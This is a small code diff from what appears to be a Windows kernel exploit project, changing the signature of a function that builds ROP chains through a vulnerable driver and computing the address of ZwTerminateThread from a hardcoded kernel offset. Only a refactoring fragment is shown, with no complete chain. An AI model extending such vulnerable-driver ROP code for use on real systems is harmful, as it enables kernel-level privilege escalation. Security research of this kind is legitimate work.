@@ -1,6 +1,6 @@
 #include "ropchains.h"
 
-void ropreturn(VulnerableDriver& driver, UINT64 ntobase, UINT64 targetret, UINT64 threadhandle) {
+void ropreturn(VulnerableDriver& driver, UINT64 ntobase, UINT64 targetret, UINT64 threadhandle, const kerneloffsets& offsets) {
 	UINT64 zero = 0;
 	UINT64 zwtermthread = ntobase + 0x6a64a0; //found with '? nt!ZwTerminateThread - nt'
 
